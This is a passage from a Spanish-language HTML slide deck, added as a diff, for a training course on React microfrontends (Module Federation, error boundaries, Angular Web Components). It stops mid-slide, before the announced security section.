@@ -1,0 +1,747 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Microfrontends con React y desarrollo seguro</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;600&family=Space+Grotesk:wght@500;700&display=swap">
+<style>
+:root{
+  --bg:#0A0F1E; --surface:#121A2E; --code:#0F1628; --line:#23304D;
+  --text:#E8EEF8; --soft:#C7D2E6; --muted:#9AA8C2; --dim:#7F8BA6;
+  --cyan:#5CD6F5; --amber:#F5B34C; --red:#FF8A8A; --violet:#C792EA; --green:#A5E075;
+  --ease:cubic-bezier(.2,.75,.2,1);
+}
+*{box-sizing:border-box}
+html,body{margin:0;height:100%;background:#0A0F1E;color:var(--text);font-family:Inter,system-ui,sans-serif;overflow:hidden}
+button{font:inherit;cursor:pointer}
+a{color:var(--cyan)}a:hover{color:#9BE7FA}
+:focus-visible{outline:3px solid var(--cyan);outline-offset:3px}
+
+#viewport{position:fixed;inset:0;overflow:hidden}
+#stage{position:absolute;left:50%;top:50%;width:1920px;height:1080px;transform-origin:center center}
+
+.slide{position:absolute;inset:0;background:var(--bg);padding:80px 120px;display:flex;flex-direction:column;gap:40px;
+  opacity:0;visibility:hidden;transform:translateX(60px);transition:opacity .5s var(--ease),transform .6s var(--ease),visibility 0s linear .6s;overflow:hidden}
+.slide.active{opacity:1;visibility:visible;transform:none;transition:opacity .5s var(--ease),transform .6s var(--ease),visibility 0s}
+.slide.prev{transform:translateX(-60px)}
+
+.eyebrow{font-family:'JetBrains Mono',monospace;font-size:24px;color:var(--cyan)}
+h1,h2,h3{margin:0;font-family:'Space Grotesk',sans-serif}
+h2{font-weight:700;font-size:72px;letter-spacing:-2px;line-height:1.05}
+h3{font-size:40px}
+p{margin:0}
+.head{display:flex;flex-direction:column;gap:12px}
+.card{background:var(--surface);border:2px solid var(--line);border-radius:20px;padding:32px;display:flex;flex-direction:column;gap:12px}
+.card.hl{border-color:var(--cyan)}
+.muted{color:var(--muted)}.soft{color:var(--soft)}
+.mono{font-family:'JetBrains Mono',monospace;font-variant-ligatures:none}
+.row{display:flex;gap:56px;flex:1;min-height:0}
+.col{display:flex;flex-direction:column;gap:24px;min-width:0}
+.grid2{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:24px}
+.grid3{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:24px}
+.grid4{display:grid;grid-template-columns:repeat(4,minmax(0,1fr));gap:24px}
+
+.code{margin:0;padding:32px;background:var(--code);border:2px solid var(--line);border-radius:20px;font-family:'JetBrains Mono',monospace;font-size:25px;line-height:1.6;color:var(--text);white-space:pre;overflow:hidden;font-variant-ligatures:none}
+.code .ln{display:inline-block;min-height:1em}
+.file{background:var(--code);border:2px solid var(--line);border-radius:24px;overflow:hidden;display:flex;flex-direction:column}
+.file>.name{padding:18px 28px;border-bottom:2px solid var(--line);font-family:'JetBrains Mono',monospace;font-size:22px;color:var(--muted);display:flex;justify-content:space-between}
+.file>.code{border:none;border-radius:0;background:transparent}
+.k{color:var(--violet)}.f{color:var(--cyan)}.h{color:var(--amber)}.s{color:var(--green)}.c{color:var(--dim)}
+
+.diagram{display:block;border-radius:20px;border:2px solid var(--line);background:#0A0F1E;object-fit:contain}
+.open-diagram{font-size:20px;color:var(--muted);text-decoration:none;font-family:'JetBrains Mono',monospace}
+.open-diagram:hover{color:var(--cyan)}
+
+/* ---------- entrada ---------- */
+[data-a]{opacity:0}
+.slide.active [data-a]{animation-duration:.75s;animation-timing-function:var(--ease);animation-fill-mode:both;animation-delay:calc(var(--d,0) * 1ms)}
+.slide.active [data-a="up"]{animation-name:a-up}
+.slide.active [data-a="down"]{animation-name:a-down}
+.slide.active [data-a="left"]{animation-name:a-left}
+.slide.active [data-a="right"]{animation-name:a-right}
+.slide.active [data-a="fade"]{animation-name:a-fade}
+.slide.active [data-a="scale"]{animation-name:a-scale}
+.slide.active [data-a="pop"]{animation-name:a-pop;animation-timing-function:cubic-bezier(.3,1.5,.5,1)}
+.slide.active [data-a="mask"]{animation-name:a-mask;animation-duration:.9s}
+@keyframes a-up{from{opacity:0;transform:translateY(40px)}to{opacity:1;transform:none}}
+@keyframes a-down{from{opacity:0;transform:translateY(-30px)}to{opacity:1;transform:none}}
+@keyframes a-left{from{opacity:0;transform:translateX(-60px)}to{opacity:1;transform:none}}
+@keyframes a-right{from{opacity:0;transform:translateX(60px)}to{opacity:1;transform:none}}
+@keyframes a-fade{from{opacity:0}to{opacity:1}}
+@keyframes a-scale{from{opacity:0;transform:scale(.94)}to{opacity:1;transform:none}}
+@keyframes a-pop{from{opacity:0;transform:scale(.6)}to{opacity:1;transform:none}}
+@keyframes a-mask{from{opacity:1;clip-path:inset(0 100% 0 0)}to{opacity:1;clip-path:inset(0 0 0 0)}}
+
+.code .ln{opacity:0}
+.slide.active .code .ln{animation:a-line .45s var(--ease) both;animation-delay:calc(var(--d,0) * 1ms)}
+@keyframes a-line{from{opacity:0;transform:translateX(-14px)}to{opacity:1;transform:none}}
+
+.flash{animation:a-flash .6s var(--ease)}
+@keyframes a-flash{0%{background:rgba(92,214,245,.28)}100%{background:transparent}}
+.bump{animation:a-bump .35s var(--ease)}
+@keyframes a-bump{0%{transform:scale(1)}40%{transform:scale(1.18)}100%{transform:scale(1)}}
+
+.pill{padding:12px 24px;border:2px solid var(--line);border-radius:999px;font-size:24px;color:var(--soft)}
+.pill.on{border-color:var(--cyan);color:var(--cyan)}
+
+/* ---------- interactivos ---------- */
+.btn{min-height:64px;padding:0 32px;border-radius:14px;border:2px solid var(--line);background:transparent;color:var(--soft);font-size:26px}
+.btn.primary{border:none;background:var(--cyan);color:var(--bg);font-family:'Space Grotesk',sans-serif;font-weight:700;font-size:30px}
+.btn.sel{background:var(--cyan);color:var(--bg);border-color:var(--cyan)}
+.btn.mono{font-family:'JetBrains Mono',monospace;font-size:28px}
+.table{border:2px solid var(--line);border-radius:24px;overflow:hidden;display:flex;flex-direction:column}
+.table .tr{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));padding:28px 32px;border-top:2px solid var(--line);align-items:center;gap:16px}
+.table > .tr:first-child{border-top:none;background:var(--surface);font-size:24px;color:var(--muted);padding:22px 32px}
+.opt{min-height:88px;padding:0 32px;text-align:left;border-radius:16px;font-family:'JetBrains Mono',monospace;font-size:28px;background:var(--surface);color:var(--text);border:2px solid var(--line);transition:background .2s,border-color .2s,color .2s,transform .2s}
+.opt:hover:not([disabled]){transform:translateX(6px);border-color:var(--cyan)}
+.opt.ok{background:#0E2A33;color:var(--cyan);border-color:var(--cyan)}
+.opt.bad{background:#2E1518;color:var(--red);border-color:var(--red)}
+input.search{height:80px;padding:0 24px;border:2px solid var(--line);border-radius:14px;background:var(--bg);color:var(--text);font-family:'JetBrains Mono',monospace;font-size:32px}
+
+/* ---------- chrome ---------- */
+#hud{position:fixed;z-index:20;left:0;right:0;bottom:0;display:flex;align-items:center;gap:16px;padding:10px 18px;font:500 14px 'JetBrains Mono',monospace;color:var(--muted);opacity:.35;transition:opacity .3s}
+#hud:hover{opacity:1}
+#hud button{background:transparent;border:1px solid var(--line);color:var(--soft);border-radius:8px;min-width:44px;min-height:44px}
+#progress{position:fixed;z-index:20;left:0;top:0;height:5px;pointer-events:none;background:var(--cyan);width:0;transition:width .5s var(--ease)}
+#count{margin-left:auto}
+
+@media (prefers-reduced-motion: reduce){
+  .slide,.slide.active{transition:none;transform:none}
+  [data-a],.code .ln{opacity:1!important;animation:none!important}
+}
+
+[hidden]{display:none!important}
+.card.am{border-color:var(--amber)}
+.lead{font-size:28px;line-height:1.45}
+.t{font-size:25px;line-height:1.45}
+.tag{font-family:'JetBrains Mono',monospace;font-size:22px;color:var(--cyan)}
+.tag.a{color:var(--amber)}.tag.r{color:var(--red)}
+.tbl{border:2px solid var(--line);border-radius:20px;overflow:hidden;display:flex;flex-direction:column}
+.tbl>div{display:grid;gap:24px;padding:18px 28px;border-top:2px solid var(--line);align-items:center;font-size:24px;line-height:1.35}
+.tbl>div:first-child{border-top:none;background:var(--surface);color:var(--muted);font-size:22px}
+.step{display:flex;gap:20px;align-items:baseline;font-size:27px;line-height:1.4}
+.step>b{font-family:'JetBrains Mono',monospace;color:var(--amber);font-size:26px;min-width:40px;font-weight:400}
+.note{padding:22px 26px;background:var(--surface);border-radius:16px;font-size:24px;line-height:1.45;color:var(--soft)}
+.blk{border:2px dashed var(--line);border-radius:18px;padding:24px;display:flex;flex-direction:column;gap:12px;transition:border-color .3s,opacity .3s}
+.btns{display:flex;gap:14px;flex-wrap:wrap}
+.btns .btn{min-height:56px;padding:0 22px;font-size:23px}
+.opt{font-size:26px;min-height:80px}
+</style>
+</head>
+<body>
+<div id="progress" aria-hidden="true"></div>
+<div id="viewport">
+<main id="stage" aria-live="polite">
+
+<!-- 01 PORTADA -->
+<section class="slide" data-title="Portada" style="padding:120px 140px;justify-content:space-between">
+<div class="mono" style="display:flex;gap:16px;font-size:24px" data-a="down"><span style="color:var(--cyan)">Programa de entrenamiento</span><span class="muted">/</span><span class="muted">Temas 4 y 5</span></div>
+<div style="display:flex;flex-direction:column;gap:36px;max-width:1560px"><h1 style="font-size:124px;line-height:1.02;letter-spacing:-3px" data-a="mask" data-d="150">Microfrontends con React y desarrollo seguro</h1>
+<p class="muted" style="font-size:36px;line-height:1.4;max-width:1300px" data-a="up" data-d="500">Un portal de comercios armado por varios equipos, y lo que hace falta para que nadie ejecute código ajeno en él.</p></div>
+<div style="display:flex;gap:16px;flex-wrap:wrap" data-stagger="80" data-base="800" data-anim="pop"><span class="pill on">React 19.3</span><span class="pill">Module Federation 2</span><span class="pill">Vite 8</span><span class="pill">Angular 22 Elements</span><span class="pill">Trusted Types</span></div>
+</section>
+
+<!-- 02 AGENDA -->
+<section class="slide" data-title="Agenda" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Agenda</span><h2 data-a="up">Un solo proyecto para los dos temas</h2></div>
+<div class="grid3" style="flex:1" data-stagger="100" data-base="250" data-anim="up"><div class="card "><h3 style="font-size:34px;color:var(--cyan)">Host y remotos</h3><p class="soft" style="font-size:31px;line-height:1.45">Module Federation con Vite, URLs que se resuelven al arrancar y una sola copia de React.</p></div><div class="card "><h3 style="font-size:34px;color:var(--cyan)">Fallas aisladas</h3><p class="soft" style="font-size:31px;line-height:1.45">Suspense, límites de error y reintento. Apagamos un remoto en vivo.</p></div><div class="card "><h3 style="font-size:34px;color:var(--cyan)">Otros frameworks</h3><p class="soft" style="font-size:31px;line-height:1.45">Reportes en Angular dentro de React, como Web Component.</p></div><div class="card am"><h3 style="font-size:34px;color:var(--amber)">XSS</h3><p class="soft" style="font-size:31px;line-height:1.45">De un alias con HTML a una sesión robada, y cómo lo frenan React y Trusted Types.</p></div><div class="card am"><h3 style="font-size:34px;color:var(--amber)">Sesión y cabeceras</h3><p class="soft" style="font-size:31px;line-height:1.45">Cookie HttpOnly, CSRF, clickjacking y una CSP que funciona con remotos.</p></div><div class="card am"><h3 style="font-size:34px;color:var(--amber)">Servidor y dependencias</h3><p class="soft" style="font-size:31px;line-height:1.45">La API decide. Las dependencias se revisan antes de instalarse.</p></div></div><p class="muted" style="font-size:24px" data-a="fade" data-d="1000">Dos bloques de 180 minutos. En azul, tema 4; en ámbar, tema 5.</p>
+</section>
+
+<!-- 03 EL CASO -->
+<section class="slide" data-title="El caso" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 4 · Microfrontends</span><h2 data-a="up">Reportes está en Angular y nadie quiere reescribirlo</h2></div>
+<div class="row" style="gap:64px"><div class="col" style="flex:.85 1 0;gap:32px;justify-content:center" data-stagger="180" data-base="300" data-anim="left">
+<p class="soft lead">El portal de comercios es React. La sección de reportes es Angular, funciona bien y tiene su propio equipo.</p><p class="soft lead">Pagos publica varias veces por semana. Hoy espera a que todo el portal salga junto.</p><p style="font-family:'Space Grotesk';font-size:42px;line-height:1.25;color:var(--cyan)">¿Pueden convivir en la misma pantalla y publicar por separado?</p></div>
+<div class="card" style="flex:1 1 0;gap:24px;padding:36px" data-a="scale" data-d="400"><span class="tag">Portal (host) · React 19.3 · localhost:5300</span><div class="note">Sesión, idioma, navegación y un espacio para cada remoto</div><div class="grid2" style="flex:1"><div class="blk" style="border-color:var(--cyan)"><h3>Pagos</h3><p class="soft t">React 19.3<br>Module Federation<br>localhost:5301</p></div><div class="blk" style="border-color:var(--red)"><h3>Reportes</h3><p class="soft t">Angular 22<br>Web Component<br>localhost:5302</p></div></div><span class="muted" style="font-size:23px">Tres procesos. Se puede apagar cualquiera de los remotos.</span></div></div>
+</section>
+
+<!-- 04 CUÁNDO CONVIENE -->
+<section class="slide" data-title="Cuándo conviene" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 4 · Microfrontends</span><h2 data-a="up">Resuelve un problema de equipos, no de código</h2></div>
+<div class="tbl" data-a="up" data-d="300"><div style="grid-template-columns:.6fr 1fr 1fr"><span>Señal</span><span>Conviene separar</span><span>Mejor un monolito modular</span></div><div style="grid-template-columns:.6fr 1fr 1fr"><span style=font-weight:600>Equipos</span><span>Varios, con ritmos de publicación distintos</span><span>Uno o dos que ya publican juntos</span></div><div style="grid-template-columns:.6fr 1fr 1fr"><span style=font-weight:600>Límites</span><span>Secciones con poco intercambio de datos</span><span>Pantallas que comparten casi todo el estado</span></div><div style="grid-template-columns:.6fr 1fr 1fr"><span style=font-weight:600>Tecnología</span><span>Hay una parte que no se puede reescribir hoy</span><span>Todo está en el mismo framework</span></div><div style="grid-template-columns:.6fr 1fr 1fr"><span style=font-weight:600>Operación</span><span>Hay CI, versiones y monitoreo por equipo</span><span>Un solo pipeline y nadie de guardia</span></div><div style="grid-template-columns:.6fr 1fr 1fr"><span style=font-weight:600>Costo aceptado</span><span>Más descargas, contratos y pruebas de integración</span><span>Ninguno de esos costos</span></div></div><p class="note" data-a="up" data-d="800">Si cambiar un botón obliga a publicar dos remotos a la vez, el corte está en el lugar equivocado.</p>
+</section>
+
+<!-- 05 HOST Y REMOTO -->
+<section class="slide" data-title="Host y remoto" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 4 · Microfrontends</span><h2 data-a="up">Un remoto publica, el host consume</h2></div>
+<div class="row" style="gap:36px"><div class="file" style="flex:1 1 0;min-width:0" data-a="left" data-d="200"><div class="name"><span>apps/pagos/vite.config.ts</span><span>remoto</span></div><pre class="code" data-base="300" style="font-size:20px;">
+base: <span class="s">`http://localhost:5301/pagos/${version}/`</span>,
+plugins: [
+  <span class="f">react</span>(),
+  <span class="f">federation</span>({
+    name: <span class="s">'pagos'</span>,
+    filename: <span class="s">'remoteEntry.js'</span>,
+    exposes: { <span class="s">'./App'</span>: <span class="s">'./src/App.tsx'</span> },
+    shared: {
+      react: { singleton: true,
+               requiredVersion: <span class="s">'^19.3.0'</span> },
+      <span class="s">'react-dom'</span>: { singleton: true,
+               requiredVersion: <span class="s">'^19.3.0'</span> },
+    },
+  }),
+]</pre></div><div class="file" style="flex:1 1 0;min-width:0" data-a="right" data-d="500"><div class="name"><span>apps/portal/vite.config.ts</span><span>host</span></div><pre class="code" data-base="600" style="font-size:20px;">
+plugins: [
+  <span class="f">react</span>(),
+  <span class="f">federation</span>({
+    name: <span class="s">'portal'</span>,
+    <span class="c">// las URLs llegan al arrancar</span>
+    remotes: {},
+    shared: {
+      react: { singleton: true,
+               requiredVersion: <span class="s">'^19.3.0'</span> },
+      <span class="s">'react-dom'</span>: { singleton: true,
+               requiredVersion: <span class="s">'^19.3.0'</span> },
+    },
+    <span class="c">// sin script extra en el HTML</span>
+    hostInitInjectLocation: <span class="s">'entry'</span>,
+  }),
+]</pre></div></div><p class="note" data-a="up" data-d="1500"><b>remoteEntry.js</b> es el archivo que publica el remoto. La URL lleva la versión: publicar 1.4.0 no pisa la 1.3.0.</p>
+</section>
+
+<!-- 06 CARGA PASO A PASO -->
+<section class="slide" data-title="Carga paso a paso" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 4 · Microfrontends</span><h2 data-a="up">Cómo llega un remoto a la pantalla</h2></div>
+<div class="row" style="gap:44px;align-items:flex-start"><div class="col" style="gap:12px" data-a="scale" data-d="200"><video class="diagram" src="media/carga-remoto.webm" muted loop playsinline preload="auto" style="width:1220px;height:704px" aria-label="Secuencia: el host pide remotos.json, valida el origen, el runtime descarga remoteEntry.js del CDN y monta ./App con el React del host"></video><a class="open-diagram" href="../diagramas/carga-remoto.html" target="_blank" rel="noopener">Abrir diagrama interactivo de Archify ↗</a></div><div class="col" style="flex:1 1 0;gap:28px" data-stagger="180" data-base="500" data-anim="right"><div><span class="tag ">Descubrir</span><p class="soft t" style="margin-top:8px">El host pregunta qué versión toca. El mismo build sirve para dev, qas y prod.</p></div><div><span class="tag a">Validar</span><p class="soft t" style="margin-top:8px">Antes de descargar, comprueba origen y versión de la URL.</p></div><div><span class="tag ">Montar</span><p class="soft t" style="margin-top:8px">El remoto usa el React que el host ya cargó.</p></div></div></div>
+</section>
+
+<!-- 07 REGISTRO DINÁMICO -->
+<section class="slide" data-title="Registro dinámico" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 4 · Microfrontends</span><h2 data-a="up">Las URLs llegan al arrancar</h2></div>
+<div class="row" style="gap:44px"><div class="file" style="flex:1.35 1 0;min-width:0" data-a="left" data-d="200"><div class="name"><span>apps/portal/src/remotos/registro.ts</span><span>simplificado</span></div><pre class="code" data-base="300" style="font-size:25px;">
+<span class="k">export</span> <span class="k">async</span> <span class="k">function</span> <span class="f">cargarPagos</span>(intento) {
+  <span class="k">const</span> { pagos } = <span class="k">await</span> <span class="f">api</span>(<span class="s">'/remotos.json'</span>)
+  <span class="k">const</span> entrada = <span class="f">validarRemoto</span>(pagos.entrada)
+
+  <span class="c">// en un reintento la URL cambia</span>
+  <span class="k">const</span> entry = intento === 0
+    ? entrada
+    : <span class="s">`${entrada}?intento=${intento}`</span>
+
+  <span class="f">registerRemotes</span>(
+    [{ name: <span class="s">'pagos'</span>, entry, <span class="k">type</span>: <span class="s">'module'</span> }],
+    { force: intento &gt; 0 },
+  )
+  <span class="k">return</span> <span class="f">loadRemote</span>(<span class="s">'pagos/App'</span>)
+}</pre></div><div class="col" style="flex:1 1 0;gap:28px" data-stagger="180" data-base="500" data-anim="right"><div><span class="tag ">import() fijo</span><p class="soft t" style="margin-top:8px"><span class="mono">import('pagos/App')</span> con <span class="mono">remotes</span> en Vite es más simple, pero deja la URL dentro del bundle.</p></div><div><span class="tag ">Registro dinámico</span><p class="soft t" style="margin-top:8px">Volver a la versión anterior es cambiar una línea de remotos.json. No se recompila el host.</p></div><div><span class="tag ">type: "module"</span><p class="soft t" style="margin-top:8px">Los remotos de Vite son módulos ES. Si se omite, el plugin asume un script global.</p></div><div><span class="tag a">force</span><p class="soft t" style="margin-top:8px">Reemplaza un remoto ya registrado. Úsalo solo para reintentar.</p></div></div></div>
+</section>
+
+<!-- 08 SUSPENSE Y LÍMITE DE ERROR -->
+<section class="slide" data-title="Suspense y límite de error" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 4 · Microfrontends</span><h2 data-a="up">Una espera y un límite por cada remoto</h2></div>
+<div class="row" style="gap:44px"><div class="file" style="flex:1.3 1 0;min-width:0" data-a="left" data-d="200"><div class="name"><span>SeccionRemota.tsx</span><span>simplificado</span></div><pre class="code" data-base="300" style="font-size:23px;">
+<span class="k">const</span> [{ Remoto, intento }, setCarga] = <span class="f">useState</span>(
+  () =&gt; ({ Remoto: <span class="f">crear</span>(cargar, 0), intento: 0 }))
+
+<span class="k">return</span> (
+  <span class="h">&lt;LimiteDeError</span>
+    onReintentar={() =&gt; <span class="f">setCarga</span>({
+      Remoto: <span class="f">crear</span>(cargar, intento + 1),
+      intento: intento + 1,
+    })}
+    respaldo={(reintentar) =&gt;
+      <span class="h">&lt;NoDisponible</span> onClick={reintentar} /&gt;}
+  &gt;
+    <span class="h">&lt;Suspense</span> fallback={<span class="h">&lt;Esqueleto</span> /&gt;}&gt;
+      <span class="h">&lt;Remoto</span> {...props} /&gt;
+    <span class="h">&lt;/Suspense</span>&gt;
+  <span class="h">&lt;/LimiteDeError</span>&gt;
+)</pre></div><div class="col" style="flex:1 1 0;gap:28px" data-stagger="180" data-base="500" data-anim="right"><div><span class="tag ">Suspense</span><p class="soft t" style="margin-top:8px">Cubre la espera: muestra el esqueleto mientras llega el código.</p></div><div><span class="tag ">Límite de error</span><p class="soft t" style="margin-top:8px">Cubre la falla de carga y los errores de render. En React 19 sigue siendo una clase.</p></div><div><span class="tag a">Reintentar</span><p class="soft t" style="margin-top:8px"><span class="mono">lazy()</span> recuerda el rechazo. Limpiar el error no basta: hay que crear otro lazy.</p></div><div><span class="tag r">Lo que no atrapa</span><p class="soft t" style="margin-top:8px">Errores en eventos o en código async propio. Esos se manejan en el remoto.</p></div></div></div>
+</section>
+
+<!-- 09 SIMULADOR DE FALLAS -->
+<section class="slide" data-title="Simulador de fallas" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 4 · Microfrontends</span><h2 data-a="up">En vivo: ¿qué pasa si un remoto se cae?</h2></div>
+<div class="row" style="gap:48px"><div class="col" style="flex:.8 1 0;gap:32px" data-a="left" data-d="200">
+<div class="col" style="gap:12px"><span class="tag">Pagos</span><div class="btns" data-sim="pagos"><button class="btn" data-v="ok">Disponible</button><button class="btn" data-v="lento">Lento</button><button class="btn" data-v="caido">404</button></div></div>
+<div class="col" style="gap:12px"><span class="tag">Reportes</span><div class="btns" data-sim="reportes"><button class="btn" data-v="ok">Disponible</button><button class="btn" data-v="lento">Lento</button><button class="btn" data-v="caido">404</button></div></div>
+<div class="col" style="gap:12px"><span class="tag a">Límite de error por remoto</span><div class="btns" data-sim="limite"><button class="btn" data-v="si">Con límite</button><button class="btn" data-v="no">Sin límite</button></div></div>
+<p class="note" id="sim-txt" role="status" style="min-height:150px"></p></div>
+<div class="card hl" style="flex:1 1 0;padding:32px;gap:24px" data-a="scale" data-d="400"><span class="mono" style="font-size:22px;color:var(--cyan)">Portal de comercios</span><div id="sim-app" class="col" style="flex:1;gap:24px"></div></div></div>
+<p class="muted" style="font-size:23px" data-a="fade" data-d="900">En el proyecto: detén el proceso de pagos, o abre <span class="mono">localhost:5300/?caer=pagos</span></p>
+</section>
+
+<!-- 10 REACT SINGLETON -->
+<section class="slide" data-title="React singleton" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 4 · Microfrontends</span><h2 data-a="up">Dos copias de React rompen los hooks</h2></div>
+<div class="row" style="gap:48px"><div class="card" style="flex:1 1 0;padding:40px;gap:24px;border-color:var(--red)" data-a="left" data-d="200"><span class="tag r">Sin singleton</span><div class="grid2"><div class="blk" style="border-color:var(--cyan)"><span class="t">Host</span><b class="mono t">React A</b></div><div class="blk" style="border-color:var(--red)"><span class="t">Pagos</span><b class="mono t">React B</b></div></div><pre class="code" style="font-size:26px;color:var(--red)" data-base="500">Error: Invalid hook call.
+Hooks can only be called inside
+of the body of a function component.</pre><p class="soft t">react-dom de la copia A prepara los hooks en A. El componente los busca en B y no encuentra nada. En producción suele verse como <span class="mono">Cannot read properties of null (reading 'useState')</span>.</p></div>
+<div class="card hl" style="flex:1 1 0;padding:40px;gap:24px" data-a="right" data-d="400"><span class="tag">Con singleton</span><div class="blk" style="border-color:var(--cyan)"><span class="t">Scope compartido</span><b class="mono t">react 19.3.1 · react-dom 19.3.1</b></div><div class="grid2"><div class="blk"><span class="t">Host</span></div><div class="blk"><span class="t">Pagos</span></div></div><p class="soft t">Una sola instancia para todos. Compártelas juntas: react y react-dom deben tener la misma versión.</p><p class="soft t">Compruébalo en la pestaña Red: desde <span class="mono">:5301</span> llega remoteEntry.js y el código de pagos, pero no react-dom.</p></div></div>
+</section>
+
+<!-- 11 ESTADO COMPARTIDO MÍNIMO -->
+<section class="slide" data-title="Estado compartido mínimo" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 4 · Microfrontends</span><h2 data-a="up">El contrato es lo único que comparten</h2></div>
+<div class="row" style="gap:44px"><div class="file" style="flex:1.1 1 0;min-width:0" data-a="left" data-d="200"><div class="name"><span>packages/contratos/index.ts</span><span>solo tipos</span></div><pre class="code" data-base="300" style="font-size:25px;">
+<span class="c">/** Sesión sin token */</span>
+<span class="k">export</span> <span class="k">interface</span> SesionPublica {
+  <span class="k">readonly</span> nombre: string
+  <span class="k">readonly</span> comercioId: string
+  <span class="k">readonly</span> rol: <span class="s">'comercio'</span> | <span class="s">'supervisor'</span>
+}
+
+<span class="k">export</span> <span class="k">interface</span> PropsPagos {
+  <span class="k">readonly</span> sesion: SesionPublica
+  <span class="k">readonly</span> idioma: <span class="s">'es-PE'</span> | <span class="s">'en-US'</span>
+  <span class="k">readonly</span> onPagoRegistrado:
+    (pago: Pago) =&gt; void
+}</pre></div><div class="col" style="flex:1 1 0;gap:28px" data-stagger="180" data-base="500" data-anim="right"><div><span class="tag ">El host da</span><p class="soft t" style="margin-top:8px">Sesión pública, idioma y tema. Nunca el token.</p></div><div><span class="tag ">El remoto avisa</span><p class="soft t" style="margin-top:8px">Con callbacks o eventos documentados. No llama a funciones internas del host.</p></div><div><span class="tag ">Cada uno guarda lo suyo</span><p class="soft t" style="margin-top:8px">La lista de pagos vive en pagos. Nadie más la necesita.</p></div><div><span class="tag r">Evita</span><p class="soft t" style="margin-top:8px">Un store global que todos leen y escriben: cualquier cambio obliga a coordinar a todos los equipos.</p></div><div><span class="tag a">Versiona</span><p class="soft t" style="margin-top:8px">Agregar un campo opcional es compatible. Quitar o renombrar es una versión mayor.</p></div></div></div>
+</section>
+
+<!-- 12 WEB COMPONENTS -->
+<section class="slide" data-title="Web Components" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 4 · Microfrontends</span><h2 data-a="up">Angular dentro de React, sin ref ni useEffect</h2></div>
+<div class="row" style="gap:36px"><div class="file" style="flex:1 1 0;min-width:0" data-a="left" data-d="200"><div class="name"><span>Antes de React 19</span><span></span></div><pre class="code" data-base="300" style="font-size:24px;">
+<span class="k">const</span> ref = <span class="f">useRef</span>(null)
+
+<span class="f">useEffect</span>(() =&gt; {
+  <span class="k">const</span> el = ref.current
+  el.periodo = periodo
+  <span class="k">const</span> f = (e) =&gt; <span class="f">onExportado</span>(e.detail)
+  el.<span class="f">addEventListener</span>(<span class="s">'exportado'</span>, f)
+  <span class="k">return</span> () =&gt;
+    el.<span class="f">removeEventListener</span>(<span class="s">'exportado'</span>, f)
+}, [periodo, onExportado])
+
+<span class="k">return</span> <span class="h">&lt;reportes-comercio</span>
+  ref={ref} comercio-id={id} /&gt;</pre></div><div class="file" style="flex:1 1 0;min-width:0" data-a="right" data-d="500"><div class="name"><span>React 19</span><span></span></div><pre class="code" data-base="600" style="font-size:24px;">
+<span class="k">return</span> (
+  <span class="h">&lt;reportes-comercio</span>
+    comercio-id={id}
+    periodo={periodo}
+    onexportado={(e) =&gt;
+      <span class="f">onExportado</span>(e.detail)}
+  /&gt;
+)
+
+<span class="c">// Angular 22, en el remoto</span>
+customElements.<span class="f">define</span>(<span class="s">'reportes-comercio'</span>,
+  <span class="f">createCustomElement</span>(ReportesComercio,
+    { injector: app.injector }))</pre></div></div><div class="grid3" data-stagger="140" data-base="1300" data-anim="up"><p class="note"><b>Atributo:</b> texto y números, como <span class="mono">comercio-id</span>.</p><p class="note"><b>Propiedad:</b> objetos, si el elemento la define, como <span class="mono">periodo</span>.</p><p class="note"><b>Evento:</b> <span class="mono">on</span> más el nombre exacto, sin camelCase.</p></div>
+</section>
+
+<!-- 13 COMPARACIÓN -->
+<section class="slide" data-title="Comparación" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 4 · Microfrontends</span><h2 data-a="up">Tres formas de integrar</h2></div>
+<div class="tbl" data-a="up" data-d="300"><div style="grid-template-columns:.72fr 1fr 1fr 1fr"><span></span><span>Module Federation</span><span>Web Components</span><span>iframe</span></div><div style="grid-template-columns:.72fr 1fr 1fr 1fr"><span style=font-weight:600>Aislamiento de código</span><span>Ninguno: mismos permisos que el host</span><span>Ninguno: mismos permisos que el host</span><span>El mayor, con otro origen y sandbox</span></div><div style="grid-template-columns:.72fr 1fr 1fr 1fr"><span style=font-weight:600>Aislamiento de estilos</span><span>No</span><span>Con Shadow DOM</span><span>Total</span></div><div style="grid-template-columns:.72fr 1fr 1fr 1fr"><span style=font-weight:600>Dependencias</span><span>Compartidas</span><span>Cada uno trae las suyas</span><span>Cada uno trae las suyas</span></div><div style="grid-template-columns:.72fr 1fr 1fr 1fr"><span style=font-weight:600>Comunicación</span><span>Props y callbacks</span><span>Atributos, propiedades y eventos</span><span>postMessage, validando event.origin</span></div><div style="grid-template-columns:.72fr 1fr 1fr 1fr"><span style=font-weight:600>Mezclar frameworks</span><span>Con un adaptador</span><span>Sí, es un estándar</span><span>Sí</span></div><div style="grid-template-columns:.72fr 1fr 1fr 1fr"><span style=font-weight:600>Úsalo para</span><span>Equipos propios con el mismo framework</span><span>Equipos propios con otro framework</span><span>Contenido de terceros o de menor confianza</span></div></div><p class="note" data-a="up" data-d="800">Shadow DOM encapsula 